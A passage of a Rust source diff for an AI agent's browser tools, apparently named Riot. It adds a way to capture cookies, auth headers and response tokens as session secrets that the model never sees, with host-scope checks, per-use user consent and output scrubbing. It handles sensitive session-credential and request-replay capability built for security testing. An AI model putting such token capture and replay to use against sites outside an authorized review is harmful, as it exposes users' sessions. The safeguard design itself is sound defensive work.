@@ -1784,7 +2019,7 @@ impl BrowserFillForm {
         &self,
         input: &serde_json::Value,
         ctx: &ToolContext,
-        used: &mut Vec<(String, String)>,
+        used: &mut Vec<crate::secrets::Used>,
     ) -> ToolOutcome {
         let Some(fields) = input.get("fields").and_then(|v| v.as_array()) else {
             return ToolOutcome::failed("缺少 fields。");
@@ -1797,14 +2032,16 @@ impl BrowserFillForm {
                 .get("value")
                 .and_then(|v| v.as_str())
                 .unwrap_or_default();
-            match resolve_env_refs(raw, used) {
-                Ok(v) => values.push(v),
-                Err(name) => return ToolOutcome::failed(missing_env_hint(&name)),
+            let mut field_used = Vec::new();
+            match crate::secrets::expand(ctx, raw, None, &mut field_used).await {
+                Ok(v) => values.push((v, crate::secrets::scopes_for_host(&field_used))),
+                Err(hint) => return ToolOutcome::failed(hint),
             }
+            used.extend(field_used);
         }
 
         let mut filled = 0usize;
-        for (i, (field, value)) in fields.iter().zip(&values).enumerate() {
+        for (i, (field, (value, scopes))) in fields.iter().zip(values).enumerate() {
             let Some(t) = type_target(field) else {
                 return ToolOutcome::failed(format!(
                     "第 {} 个字段没给定位:ref / selector / target_text 之一。",
@@ -1813,7 +2050,7 @@ impl BrowserFillForm {
             };
             // 逐个字段都不 submit —— 中途按回车可能提前提交，把还没填的字段
             // 丢在半张表上。提交统一留到最后走 submit 目标。
-            match ctx.browser.type_text(t.clone(), value, false).await {
+            match type_value(ctx, t.clone(), &value, false, scopes).await {
                 Ok(_) => filled += 1,
                 Err(e) => {
                     // 如实报第几个坏了:前面几个已经填进页面了，模型需要知道
@@ -2710,8 +2947,34 @@ fn tab_id(input: &serde_json::Value) -> Option<u32> {
 #[derive(Debug, serde::Deserialize, schemars::JsonSchema)]
 #[allow(dead_code)]
 struct EvaluateInput {
-    /// 要在页面里执行的 JS 表达式。支持 await。返回值会整形成文本。
+    /// 要在页面里执行的 JS 表达式。支持 await。返回值会整形成文本。给了
+    /// `secrets` 时必须是一个函数源码，如 `(secrets) => localStorage.setItem('t', secrets.TOKEN)`。
     expression: String,
+    /// 不看结果，把表达式的结果（必须是字符串）存成会话里的机密值，之后用
+    /// `${env:这个名字}` 引用。
+    #[serde(default)]
+    save_as: Option<String>,
+    /// 要传进脚本的机密值名字。脚本收到一个对象参数 `{名字: 值}`；值不拼进
+    /// 脚本文本，你也看不到。每次都要用户确认。
+    #[serde(default)]
+    secrets: Option<Vec<String>>,
+}
+
+/// evaluate 的 `secrets` 参数（去重、按出现顺序）。
+fn evaluate_secret_names(input: &serde_json::Value) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new();
+    for n in input
+        .get("secrets")
+        .and_then(|v| v.as_array())
+        .into_iter()
+        .flatten()
+        .filter_map(|v| v.as_str())
+    {
+        if !out.iter().any(|x| x == n) {
+            out.push(n.to_owned());
+        }
+    }
+    out
 }
 
 pub struct BrowserEvaluate;
@@ -2738,7 +3001,15 @@ impl Tool for BrowserEvaluate {
              user could never produce.\n\
              - NEVER dump the DOM with it. {BROWSER_SNAPSHOT} returns the same \
              information already condensed; a raw `outerHTML` is truncated and mostly \
-             markup noise."
+             markup noise.\n\
+             {SAVE_AS_PROMPT} With `save_as` the expression must evaluate to a string \
+             (e.g. `localStorage.getItem('token')`).\n\
+             - To hand a stored secret to page script (e.g. put a token into \
+             `localStorage`), list its names in `secrets` and write `expression` as a \
+             function taking one object: `(secrets) => localStorage.setItem('t', \
+             secrets.API_TOKEN)`. The value is passed as an argument, never shown to \
+             you, only allowed on sites in its scope, and the user confirms every time. \
+             Do NOT return the value from the function."
         )
     }
 
@@ -2771,19 +3042,50 @@ impl Tool for BrowserEvaluate {
     async fn validate_input(
         &self,
         input: &serde_json::Value,
-        _ctx: &ToolContext,
+        ctx: &ToolContext,
     ) -> Result<(), ValidationError> {
         match input.get("expression").and_then(|v| v.as_str()) {
-            Some(e) if !e.trim().is_empty() => Ok(()),
-            _ => Err(ValidationError::rejected("缺少要执行的 expression。")),
+            Some(e) if !e.trim().is_empty() => {}
+            _ => return Err(ValidationError::rejected("缺少要执行的 expression。")),
         }
+        check_save_as(input)?;
+        let names = evaluate_secret_names(input);
+        if names.is_empty() {
+            return Ok(());
+        }
+        if save_as_arg(input).is_some() {
+            return Err(ValidationError::rejected(
+                "save_as 和 secrets 不能一起用：一个是把值存下来，一个是把值交给脚本。",
+            ));
+        }
+        for n in &names {
+            if !riot_protocol::secret::valid_env_name(n) {
+                return Err(ValidationError::rejected(format!("secrets 里的名字 {n} 不合法。")));
+            }
+            if let crate::user_env::Lookup::Missing = crate::user_env::lookup(ctx.session_id.as_str(), n) {
+                return Err(ValidationError::rejected(crate::secrets::missing_hint(n)));
+            }
+        }
+        precheck_page(ctx, &names).await
     }
 
     fn check_permissions(
         &self,
-        _input: &serde_json::Value,
+        input: &serde_json::Value,
         ctx: &PermissionContext,
     ) -> PermissionResult {
+        // 把机密值交给脚本：每次都问，不给"总是允许" —— 脚本拿到值以后送去
+        // 哪，执行方看不到。
+        let names = evaluate_secret_names(input);
+        if let Some(ask) = crate::secrets::consent(
+            &names,
+            "web",
+            ui_text!("tools.ask.secret.evaluate", names = names.join(", ")),
+            ctx,
+            false,
+        ) {
+            return ask;
+        }
         // 高权限:任意 JS 能读会话、发请求。默认问一次（可"总是允许"），
         // 「自动」压得过它——bypass 的语义正是信任 agent 做开发。
         single_consent(
@@ -2799,11 +3101,55 @@ impl Tool for BrowserEvaluate {
             .get("expression")
             .and_then(|v| v.as_str())
             .unwrap_or_default();
+        if let Some(save_as) = save_as_arg(&input) {
+            let source = riot_protocol::secret::SecretSource::Evaluate {
+                expression: expr.to_owned(),
+            };
+            return capture_from_host(&ctx, save_as, source).await;
+        }
+        let names = evaluate_secret_names(&input);
+        if !names.is_empty() {
+            return evaluate_with_secrets(&ctx, expr, &names).await;
+        }
         match ctx.browser.evaluate(expr).await {
             Ok(out) => ToolOutcome::ok_text(out),
             Err(e) => ToolOutcome::failed(interact_hint(e)),
         }
     }
+}
+
+/// 把机密值作为参数交给页面里的一个函数。值走 CDP 的参数通道、宿主执行前按
+/// 当前页面的 host 复核范围；结果里出现值时换回引用。
+async fn evaluate_with_secrets(ctx: &ToolContext, function: &str, names: &[String]) -> ToolOutcome {
+    let mut used = Vec::new();
+    let mut args = serde_json::Map::new();
+    for n in names {
+        // 借 expand 统一处理"找不到 / 已失效"，去向留给宿主复核。
+        match crate::secrets::expand(ctx, &format!("${{env:{n}}}"), None, &mut used).await {
+            Ok(v) => {
+                args.insert(n.clone(), serde_json::Value::String(v));
+            }
+            Err(hint) => return ToolOutcome::failed(hint),
+        }
+    }
+    // 范围全是「不限」时也要复核"是个网页"：给一份不限的范围，宿主照样走核对。
+    let mut scopes = crate::secrets::scopes_for_host(&used);
+    if scopes.is_empty() {
+        scopes = vec![riot_protocol::secret::default_scope()];
+    }
+    let outcome = match ctx
+        .browser
+        .evaluate_with_secrets(
+            function,
+            riot_protocol::secret::Secret::new(serde_json::Value::Object(args)),
+            scopes,
+        )
+        .await
+    {
+        Ok(out) => ToolOutcome::ok_text(out),
+        Err(e) => ToolOutcome::failed(interact_hint(e)),
+    };
+    crate::secrets::scrub_outcome(outcome, &used)
 }
 
 // ── 文件上传 ──────────────────────────────────────────
@@ -2916,6 +3262,64 @@ impl Tool for BrowserUpload {
 
 // ── Cookie ────────────────────────────────────────────
 
+/// 读 Cookie 的入参。
+#[derive(Debug, serde::Deserialize, schemars::JsonSchema)]
+#[allow(dead_code)]
+struct CookiesInput {
+    /// 只看这个名字的 Cookie，并给出完整的值。不给:列出全部，值截断显示。
+    #[serde(default)]
+    name: Option<String>,
+    /// 不看值，把 `name` 这条 Cookie 的值存成会话里的机密值，之后用
+    /// `${env:这个名字}` 引用。名字规则同环境变量（字母、数字、下划线）。
+    #[serde(default)]
+    save_as: Option<String>,
+    /// 同名多条时用来指定存哪一条。
+    #[serde(default)]
+    domain: Option<String>,
+    /// 同名多条时用来指定存哪一条。
+    #[serde(default)]
+    path: Option<String>,
+}
+
+/// 从宿主取一个值存进会话层，回给模型一份不含值的说明。
+async fn capture_from_host(
+    ctx: &ToolContext,
+    save_as: &str,
+    source: riot_protocol::secret::SecretSource,
+) -> ToolOutcome {
+    match ctx.browser.fetch_secret(source).await {
+        Ok(c) => match crate::secrets::capture(ctx, save_as, c.value.into_inner(), &c.describe, c.scope).await {
+            Ok(text) => ToolOutcome::ok_text(text),
+            Err(e) => ToolOutcome::failed(e),
+        },
+        Err(e) => ToolOutcome::failed(interact_hint(e)),
+    }
+}
+
+/// `save_as` 参数（非空才算）。
+fn save_as_arg(input: &serde_json::Value) -> Option<&str> {
+    input
+        .get("save_as")
+        .and_then(|v| v.as_str())
+        .filter(|s| !s.is_empty())
+}
+
+/// `save_as` 的名字规则同环境变量，提前拒掉，别等取完值再报。
+fn check_save_as(input: &serde_json::Value) -> Result<(), ValidationError> {
+    match save_as_arg(input) {
+        Some(n) if !riot_protocol::secret::valid_env_name(n) => Err(ValidationError::rejected(
+            format!("save_as 的名字 {n} 不合法：只能用字母、数字、下划线，且不能以数字开头。"),
+        )),
+        _ => Ok(()),
+    }
+}
+
+/// 取值时共用的提示词一段。
+const SAVE_AS_PROMPT: &str = "- When you need the value to USE later (replay with it, fill it in, \
+     pass it to a command) rather than to look at, pass `save_as: \"NAME\"`: the value is stored \
+     for this session WITHOUT being shown to you, and you refer to it as `${env:NAME}` where values \
+     are accepted. Prefer this over reading the value and copying it into the next call.";
+
 pub struct BrowserCookies;
 
 #[async_trait::async_trait]
@@ -2931,15 +3335,34 @@ impl Tool for BrowserCookies {
              \n\
              - Use it for login-state debugging and session security review — the \
              attributes are the point, and `document.cookie` cannot see HttpOnly ones.\n\
+             - Without `name` every cookie is listed and long values are cut short. \
+             Pass `name` to get only the cookies with that name, with their full value \
+             and path — e.g. to decode a JWT session token.\n\
              - To change or delete a cookie use {BROWSER_SET_COOKIE}.\n\
              - For `localStorage` or `sessionStorage` use {BROWSER_EVALUATE}.\n\
              - Cookie values are credentials. Do NOT echo them into your reply or into \
-             a file; refer to a cookie by name and describe its attributes."
+             a file; refer to a cookie by name and describe its attributes.\n\
+             {SAVE_AS_PROMPT} `save_as` needs `name`; when several cookies share the name, \
+             add `domain` / `path`."
         )
     }
 
     fn input_schema(&self) -> schemars::Schema {
-        schemars::schema_for!(NoInput)
+        schemars::schema_for!(CookiesInput)
+    }
+
+    async fn validate_input(
+        &self,
+        input: &serde_json::Value,
+        _ctx: &ToolContext,
+    ) -> Result<(), ValidationError> {
+        check_save_as(input)?;
+        if save_as_arg(input).is_some()
+            && input.get("name").and_then(|v| v.as_str()).filter(|s| !s.is_empty()).is_none()
+        {
+            return Err(ValidationError::rejected("save_as 要和 name 一起给：存哪一条 Cookie。"));
+        }
+        Ok(())
     }
 
     fn describe(&self, _input: &serde_json::Value) -> UiText {
@@ -2964,8 +3387,22 @@ impl Tool for BrowserCookies {
         )
     }
 
-    async fn call(&self, _input: serde_json::Value, ctx: ToolContext) -> ToolOutcome {
-        match ctx.browser.cookies().await {
+    async fn call(&self, input: serde_json::Value, ctx: ToolContext) -> ToolOutcome {
+        let name = input
+            .get("name")
+            .and_then(|v| v.as_str())
+            .filter(|s| !s.is_empty())
+            .map(ToOwned::to_owned);
+        if let (Some(save_as), Some(name)) = (save_as_arg(&input), name.clone()) {
+            let text = |k: &str| input.get(k).and_then(|v| v.as_str()).map(ToOwned::to_owned);
+            let source = riot_protocol::secret::SecretSource::Cookie {
+                name,
+                domain: text("domain"),
+                path: text("path"),
+            };
+            return capture_from_host(&ctx, save_as, source).await;
+        }
+        match ctx.browser.cookies(name).await {
             Ok(out) => ToolOutcome::ok_text(out),
             Err(e) => ToolOutcome::failed(interact_hint(e)),
         }
@@ -2983,7 +3420,8 @@ struct SetCookieInput {
     action: Option<String>,
     /// Cookie 名。
     name: String,
-    /// 新的值。set 必填。
+    /// 新的值。set 必填。可以写 `${env:NAME}` 引用保存的机密值（会话里
+    /// save_as 存的、或设置里的环境变量），真值由 Riot 填入。
     #[serde(default)]
     value: Option<String>,
     /// Cookie 的 domain，必须和当前页面的 host 匹配。带前导点（`.example.com`）
@@ -3053,7 +3491,7 @@ impl Tool for BrowserSetCookie {
     async fn validate_input(
         &self,
         input: &serde_json::Value,
-        _ctx: &ToolContext,
+        ctx: &ToolContext,
     ) -> Result<(), ValidationError> {
         if input
             .get("name")
@@ -3066,15 +3504,19 @@ impl Tool for BrowserSetCookie {
         match input.get("action").and_then(|v| v.as_str()) {
             Some("delete") => Ok(()),
             None | Some("set") => {
-                if input.get("value").and_then(|v| v.as_str()).is_none() {
+                let Some(value) = input.get("value").and_then(|v| v.as_str()) else {
                     return Err(ValidationError::rejected("set 要给 value。"));
-                }
+                };
                 match input.get("same_site").and_then(|v| v.as_str()) {
-                    None | Some("Strict" | "Lax" | "None") => Ok(()),
-                    Some(_) => Err(ValidationError::rejected(
-                        "same_site 要是 Strict / Lax / None。",
-                    )),
+                    None | Some("Strict" | "Lax" | "None") => {}
+                    Some(_) => {
+                        return Err(ValidationError::rejected(
+                            "same_site 要是 Strict / Lax / None。",
+                        ));
+                    }
                 }
+                check_ref_names(value)?;
+                precheck_page(ctx, &crate::secrets::names_in(value)).await
             }
             Some(_) => Err(ValidationError::rejected("action 要是 set / delete。")),
         }
@@ -3082,9 +3524,19 @@ impl Tool for BrowserSetCookie {
 
     fn check_permissions(
         &self,
-        _input: &serde_json::Value,
+        input: &serde_json::Value,
         ctx: &PermissionContext,
     ) -> PermissionResult {
+        let names = crate::secrets::names_in(input.get("value").and_then(|v| v.as_str()).unwrap_or(""));
+        if let Some(ask) = crate::secrets::consent(
+            &names,
+            "web",
+            ui_text!("tools.ask.secret.cookie", names = names.join(", ")),
+            ctx,
+            true,
+        ) {
+            return ask;
+        }
         // 改 Cookie 能换掉登录态。和读分开问:允许看不等于允许改。
         single_consent(
             ctx,
@@ -3102,6 +3554,7 @@ impl Tool for BrowserSetCookie {
                 .map(ToOwned::to_owned)
         };
         let name = text("name").unwrap_or_default();
+        let mut used = Vec::new();
         let op = match input.get("action").and_then(|v| v.as_str()) {
             Some("delete") => CookieOp::Delete {
                 name,
@@ -3110,7 +3563,10 @@ impl Tool for BrowserSetCookie {
             },
             None | Some("set") => CookieOp::Set {
                 name,
-                value: text("value").unwrap_or_default(),
+                value: match crate::secrets::expand(&ctx, &text("value").unwrap_or_default(), None, &mut used).await {
+                    Ok(v) => v,
+                    Err(hint) => return ToolOutcome::failed(hint),
+                },
                 domain: text("domain"),
                 path: text("path"),
                 http_only: input.get("http_only").and_then(serde_json::Value::as_bool),
@@ -3120,10 +3576,17 @@ impl Tool for BrowserSetCookie {
             },
             Some(other) => return ToolOutcome::failed(format!("不认识的 action: {other}")),
         };
-        match ctx.browser.set_cookie(op).await {
+        let scopes = crate::secrets::scopes_for_host(&used);
+        let res = if scopes.is_empty() {
+            ctx.browser.set_cookie(op).await
+        } else {
+            ctx.browser.set_cookie_guarded(op, scopes).await
+        };
+        let outcome = match res {
             Ok(out) => ToolOutcome::ok_text(out),
             Err(e) => ToolOutcome::failed(interact_hint(e)),
-        }
+        };
+        crate::secrets::scrub_outcome(outcome, &used)
     }
 }
 
@@ -3146,6 +3609,16 @@ struct NetworkInput {
     /// 数组长度、样本）。要拿数据做处理时用它，而不是把全文读进对话。
     #[serde(default)]
     save: bool,
+    /// detail 时不看值，把 `header` 这个头的值存成会话里的机密值，之后用
+    /// `${env:这个名字}` 引用。
+    #[serde(default)]
+    save_as: Option<String>,
+    /// 配合 save_as：要存的头名（不分大小写），如 `authorization`、`set-cookie`。
+    #[serde(default)]
+    header: Option<String>,
+    /// 配合 save_as：`request`（请求头，默认）或 `response`（响应头）。
+    #[serde(default)]
+    side: Option<String>,
 }
 
 pub struct BrowserNetwork;
@@ -3177,7 +3650,9 @@ impl Tool for BrowserNetwork {
              - ALWAYS `filter` before asking for a bare `list` on a busy page; \
              otherwise analytics and font requests crowd out the one you care about.\n\
              - To change or block traffic use {BROWSER_INTERCEPT}; to re-send a request \
-             use {BROWSER_REPLAY}; to hand a trace to a human use {BROWSER_HAR}."
+             use {BROWSER_REPLAY}; to hand a trace to a human use {BROWSER_HAR}.\n\
+             {SAVE_AS_PROMPT} Here: `action: detail` with `request_id`, `header` (e.g. \
+             `authorization`) and `side` (`request`, the default, or `response`)."
         )
     }
 
@@ -3223,6 +3698,21 @@ impl Tool for BrowserNetwork {
         input: &serde_json::Value,
         _ctx: &ToolContext,
     ) -> Result<(), ValidationError> {
+        check_save_as(input)?;
+        if save_as_arg(input).is_some() {
+            if input.get("action").and_then(|v| v.as_str()) != Some("detail") {
+                return Err(ValidationError::rejected("save_as 只配 action: detail 用。"));
+            }
+            if input.get("header").and_then(|v| v.as_str()).filter(|h| !h.is_empty()).is_none() {
+                return Err(ValidationError::rejected("save_as 要配 header：存哪个头的值。"));
+            }
+            if !matches!(
+                input.get("side").and_then(|v| v.as_str()),
+                None | Some("request" | "response")
+            ) {
+                return Err(ValidationError::rejected("side 要是 request 或 response。"));
+            }
+        }
         match input.get("action").and_then(|v| v.as_str()) {
             None | Some("list" | "audit") => Ok(()),
             Some("detail") => {
@@ -3254,6 +3744,22 @@ impl Tool for BrowserNetwork {
             },
             "audit" => NetQuery::Audit,
             "detail" => match input.get("request_id").and_then(|v| v.as_str()) {
+                Some(id) if save_as_arg(&input).is_some() => {
+                    let source = riot_protocol::secret::SecretSource::Header {
+                        request_id: id.to_owned(),
+                        side: input
+                            .get("side")
+                            .and_then(|v| v.as_str())
+                            .unwrap_or("request")
+                            .to_owned(),
+                        header: input
+                            .get("header")
+                            .and_then(|v| v.as_str())
+                            .unwrap_or_default()
+                            .to_owned(),
+                    };
+                    return capture_from_host(&ctx, save_as_arg(&input).unwrap_or_default(), source).await;
+                }
                 Some(id) if save_requested(&input) => {
                     return match ctx
                         .browser
@@ -3301,6 +3807,53 @@ struct ReplayInput {
     /// 响应体截断着直接显示。
     #[serde(default)]
     save: bool,
+    /// 不看响应，把响应里的一个值存成会话里的机密值，之后用 `${env:这个名字}`
+    /// 引用。默认存整个响应体；配 `json_path` 取 JSON 里的一个字段，配
+    /// `save_header` 取一个响应头。
+    #[serde(default)]
+    save_as: Option<String>,
+    /// 配合 save_as：JSON 响应里字段的点号路径，如 `data.access_token`、`items.0.key`。
+    #[serde(default)]
+    json_path: Option<String>,
+    /// 配合 save_as：要存的响应头名（不分大小写）。
+    #[serde(default)]
+    save_header: Option<String>,
+}
+
+/// replay 的请求头值和请求体里引用到的名字。
+fn replay_secret_names(input: &serde_json::Value) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new();
+    let header_values = input
+        .get("headers")
+        .and_then(|h| h.as_object())
+        .into_iter()
+        .flat_map(|o| o.values())
+        .filter_map(|v| v.as_str());
+    for t in header_values.chain(input.get("body").and_then(|b| b.as_str())) {
+        for n in crate::secrets::names_in(t) {
+            if !out.contains(&n) {
+                out.push(n);
+            }
+        }
+    }
+    out
+}
+
+/// 按点号路径取 JSON 里的一个值。字符串原样，数字 / 布尔转成文本，别的不认。
+fn json_at(v: &serde_json::Value, path: &str) -> Option<String> {
+    let mut cur = v;
+    for seg in path.split('.').filter(|s| !s.is_empty()) {
+        cur = match cur {
+            serde_json::Value::Array(a) => a.get(seg.parse::<usize>().ok()?)?,
+            other => other.get(seg)?,
+        };
+    }
+    match cur {
+        serde_json::Value::String(s) => Some(s.clone()),
+        serde_json::Value::Number(n) => Some(n.to_string()),
+        serde_json::Value::Bool(b) => Some(b.to_string()),
+        _ => None,
+    }
 }
 
 pub struct BrowserReplay;
@@ -3332,7 +3885,13 @@ impl Tool for BrowserReplay {
              - To sweep many values through one parameter, use {BROWSER_FUZZ}.\n\
              - The body shown is cut at a few thousand characters. To keep the full \
              response for processing, pass `save: true`: it is written to a file and \
-             you get the path, size and data shape instead of the text."
+             you get the path, size and data shape instead of the text.\n\
+             - Header values and the body may use `${{env:NAME}}` for stored secrets \
+             (saved with `save_as` or set in Settings → Environment Variables); a value is \
+             only sent to hosts its scope allows.\n\
+             {SAVE_AS_PROMPT} Here: `json_path` (e.g. `data.access_token`) picks a field of \
+             a JSON response, `save_header` picks a response header; without either the \
+             whole body is stored."
         )
     }
 
@@ -3356,12 +3915,39 @@ impl Tool for BrowserReplay {
     async fn validate_input(
         &self,
         input: &serde_json::Value,
-        _ctx: &ToolContext,
+        ctx: &ToolContext,
     ) -> Result<(), ValidationError> {
-        match input.get("url").and_then(|v| v.as_str()) {
-            Some(u) if target_host(u).is_some() => Ok(()),
-            _ => Err(ValidationError::rejected("url 要是含协议的完整地址。")),
+        let url = match input.get("url").and_then(|v| v.as_str()) {
+            Some(u) if target_host(u).is_some() => u,
+            _ => return Err(ValidationError::rejected("url 要是含协议的完整地址。")),
+        };
+        check_save_as(input)?;
+        if save_as_arg(input).is_some()
+            && input.get("json_path").is_some()
+            && input.get("save_header").is_some()
+        {
+            return Err(ValidationError::rejected("json_path 和 save_header 只能选一个。"));
         }
+        let names = replay_secret_names(input);
+        for n in &names {
+            if !riot_protocol::secret::valid_env_name(n) {
+                return Err(ValidationError::rejected(format!("`${{env:{n}}}` 里的变量名不合法。")));
+            }
+        }
+        let dest = riot_protocol::secret::Destination::Web(
+            riot_protocol::secret::url_host(url).unwrap_or_default(),
+        );
+        for n in &names {
+            if let crate::user_env::Lookup::Found { scope, .. } =
+                crate::user_env::lookup(ctx.session_id.as_str(), n)
+                && !riot_protocol::secret::scope_allows(&scope, &dest)
+            {
+                return Err(ValidationError::rejected(crate::secrets::out_of_scope_hint(
+                    n, &scope, &dest,
+                )));
+            }
+        }
+        Ok(())
     }
 
     fn check_permissions(
@@ -3369,7 +3955,24 @@ impl Tool for BrowserReplay {
         input: &serde_json::Value,
         ctx: &PermissionContext,
     ) -> PermissionResult {
-        pentest_gate(input.get("url").and_then(|v| v.as_str()), ctx)
+        let gate = pentest_gate(input.get("url").and_then(|v| v.as_str()), ctx);
+        if matches!(gate, PermissionResult::Deny { .. }) {
+            return gate;
+        }
+        let names = replay_secret_names(input);
+        let host = input
+            .get("url")
+            .and_then(|v| v.as_str())
+            .and_then(riot_protocol::secret::url_host)
+            .unwrap_or_default();
+        crate::secrets::consent(
+            &names,
+            "web",
+            ui_text!("tools.ask.secret.request", names = names.join(", "), host = host),
+            ctx,
+            true,
+        )
+        .unwrap_or(gate)
     }
 
     async fn call(&self, input: serde_json::Value, ctx: ToolContext) -> ToolOutcome {
@@ -3383,20 +3986,113 @@ impl Tool for BrowserReplay {
             .and_then(|v| v.as_str())
             .unwrap_or("GET")
             .to_uppercase();
-        let headers = input
+        // 请求头的值和请求体里的 `${env:}` 在这里换成真值，去向就是这个 URL 的
+        // host：它写在入参里、执行时不会变，所以在这一层核对范围就够了。
+        let dest = riot_protocol::secret::Destination::Web(
+            riot_protocol::secret::url_host(&url).unwrap_or_default(),
+        );
+        let mut used = Vec::new();
+        let mut headers = input
             .get("headers")
             .cloned()
             .unwrap_or(serde_json::Value::Null);
-        let body = input
-            .get("body")
-            .and_then(|v| v.as_str())
-            .map(ToOwned::to_owned);
+        if let Some(obj) = headers.as_object_mut() {
+            for v in obj.values_mut() {
+                if let Some(t) = v.as_str() {
+                    match crate::secrets::expand(&ctx, t, Some(&dest), &mut used).await {
+                        Ok(x) => *v = serde_json::Value::String(x),
+                        Err(hint) => return ToolOutcome::failed(hint),
+                    }
+                }
+            }
+        }
+        let body = match input.get("body").and_then(|v| v.as_str()) {
+            Some(b) => match crate::secrets::expand(&ctx, b, Some(&dest), &mut used).await {
+                Ok(x) => Some(x),
+                Err(hint) => return ToolOutcome::failed(hint),
+            },
+            None => None,
+        };
+        if let Some(save_as) = save_as_arg(&input) {
+            let outcome = capture_replay(&ctx, &input, save_as, &url, &method, headers, body).await;
+            return crate::secrets::scrub_outcome(outcome, &used);
+        }
         let save = save_requested(&input);
-        match ctx.browser.replay(&url, &method, headers, body, save).await {
+        let outcome = match ctx.browser.replay(&url, &method, headers, body, save).await {
             Ok(out) if save => save_replay(&ctx, &out).await,
             Ok(out) => ToolOutcome::ok_text(out),
             Err(e) => ToolOutcome::failed(interact_hint(e)),
+        };
+        crate::secrets::scrub_outcome(outcome, &used)
+    }
+}
+
+/// replay 的 `save_as`：发请求、从响应里取值存进会话层，响应本身不给模型看。
+async fn capture_replay(
+    ctx: &ToolContext,
+    input: &serde_json::Value,
+    save_as: &str,
+    url: &str,
+    method: &str,
+    headers: serde_json::Value,
+    body: Option<String>,
+) -> ToolOutcome {
+    let raw = match ctx.browser.replay(url, method, headers, body, true).await {
+        Ok(r) => r,
+        Err(e) => return ToolOutcome::failed(interact_hint(e)),
+    };
+    let v: serde_json::Value = serde_json::from_str(&raw).unwrap_or(serde_json::Value::Null);
+    if let Some(err) = v.get("error").and_then(|e| e.as_str()) {
+        return ToolOutcome::failed(format!(
+            "重放失败：{err}\n（跨源请求会撞 CORS —— 同源接口才能带会话重放。）"
+        ));
+    }
+    let status = v.get("status").and_then(|s| s.as_i64()).unwrap_or(0);
+    let host = riot_protocol::secret::url_host(url).unwrap_or_default();
+    let path_part = url
+        .splitn(4, '/')
+        .nth(3)
+        .map(|p| format!("/{}", p.split(['?', '#']).next().unwrap_or_default()))
+        .unwrap_or_else(|| "/".to_owned());
+    let (value, what) = if let Some(h) = input.get("save_header").and_then(|v| v.as_str()) {
+        let want = h.to_ascii_lowercase();
+        let found = v
+            .get("headers")
+            .and_then(|o| o.as_object())
+            .and_then(|o| o.iter().find(|(k, _)| k.to_ascii_lowercase() == want))
+            .and_then(|(_, v)| v.as_str())
+            .map(ToOwned::to_owned);
+        (found, format!("响应头 {h}"))
+    } else {
+        let body = v.get("body").and_then(|b| b.as_str()).unwrap_or_default();
+        match input.get("json_path").and_then(|p| p.as_str()) {
+            Some(p) => (
+                serde_json::from_str::<serde_json::Value>(body)
+                    .ok()
+                    .and_then(|j| json_at(&j, p)),
+                format!("响应里的 {p}"),
+            ),
+            None => (Some(body.to_owned()), "响应体".to_owned()),
         }
+    };
+    let Some(value) = value.filter(|v| !v.is_empty()) else {
+        return ToolOutcome::failed(format!(
+            "状态 {status}：响应里没有找到要存的{what}，什么都没存。先不带 save_as 重放一次看看\
+             响应长什么样（值会被遮住，但结构看得到）。"
+        ));
+    };
+    let source = format!("{host} 的 {method} {path_part} {what}");
+    match crate::secrets::capture(
+        ctx,
+        save_as,
+        value,
+        &source,
+        riot_protocol::secret::web_scope_for(&host),
+    )
+    .await
+    {
+        Ok(text) => ToolOutcome::ok_text(format!("状态 {status}。{text}")),
+        Err(e) => ToolOutcome::failed(e),
     }
 }
 
@@ -4398,6 +5094,100 @@ fn interact_consent(ctx: &PermissionContext) -> PermissionResult {
 ///
 /// `[约束]` 理由必须是 `Consent`、规划模式 Passthrough —— 和 [`interact_consent`]
 /// 同一套道理:「自动」档该压得过它，规划模式交给决策链拒绝而不是在这儿抢答。
+/// 别的工具要在页面里跑任意 JS 时，照 BrowserEvaluate 的规则判：整工具 deny
+/// 拒、ask 规则照问（不让「自动」压过）、allow 规则放行（交回决策链，安全
+/// 检查照做），其余是一次和 BrowserEvaluate 相同的例行确认。
+fn evaluate_rules_verdict(ctx: &PermissionContext) -> PermissionResult {
+    evaluate_rule_hit(ctx).unwrap_or_else(|| {
+        single_consent(
+            ctx,
+            BROWSER_EVALUATE,
+            ui_text!("tools.ask.browser.evaluate"),
+            "evaluate",
+        )
+    })
+}
+
+/// BrowserEvaluate 的整工具规则命中了哪条：deny → `Deny`，ask → `Ask(Rule)`，
+/// allow → `Passthrough`（交回决策链）。没有规则 → `None`，由调用方决定怎么问。
+fn evaluate_rule_hit(ctx: &PermissionContext) -> Option<PermissionResult> {
+    let rules = riot_permissions::RuleSet::new(ctx.rules.clone());
+    if let Some(r) = rules.tool_rule(BROWSER_EVALUATE, RuleDecision::Deny) {
+        return Some(PermissionResult::Deny {
+            message: format!("`{BROWSER_EVALUATE}` 被规则禁用，截帧的 `step_js` 同样不能执行"),
+            reason: DecisionReason::Rule {
+                source: r.source,
+                pattern: BROWSER_EVALUATE.to_owned(),
+            },
+        });
+    }
+    if let Some(r) = rules.tool_rule(BROWSER_EVALUATE, RuleDecision::Ask) {
+        return Some(PermissionResult::Ask {
+            message: ui_text!("tools.ask.browser.evaluate"),
+            suggestions: Vec::new(),
+            reason: DecisionReason::Rule {
+                source: r.source,
+                pattern: BROWSER_EVALUATE.to_owned(),
+            },
+        });
+    }
+    if rules.tool_rule(BROWSER_EVALUATE, RuleDecision::Allow).is_some() {
+        return Some(PermissionResult::Passthrough);
+    }
+    None
+}
+
+/// 规划中要落盘的截图。和规划里的命令同一条规矩（`bash::in_planning`）：
+/// **不动用户的东西**，别的照常。
+///
+/// - 落到临时目录（`save_to` 是 `/tmp`、`$TMPDIR` 下的绝对路径，判据和命令
+///   共用 `scratch::is_scratch`），或不给 `save_to`（截帧落到会话工件目录，
+///   在应用数据目录里、不在项目里）：改成一次例行询问交给权限档 —— 改前拍
+///   基线、把草图渲染成 PNG 放进计划，都是规划里的正经活。
+/// - 其余（相对路径落在项目里、家目录、别处）：不表态，决策链按"规划中
+///   没人替它说话的写操作"拒掉。
+///
+/// `step_js` 照 BrowserEvaluate 的规则办：拒的拒、ask 规则照问（不让「自动」
+/// 压过）、没规则就问的是"跑 JS"而不是"写文件"。
+///
+/// `[约束]` 这里的询问**不给**"总是允许"。给的是整工具 allow 规则 —— 规划
+/// 认这种规则，点一次以后往项目里写也不拦了。
+fn planning_screenshot_verdict(
+    save_to: Option<PathBuf>,
+    step_js: bool,
+    ctx: &PermissionContext,
+) -> PermissionResult {
+    let fair_game = save_to.is_none_or(|p| {
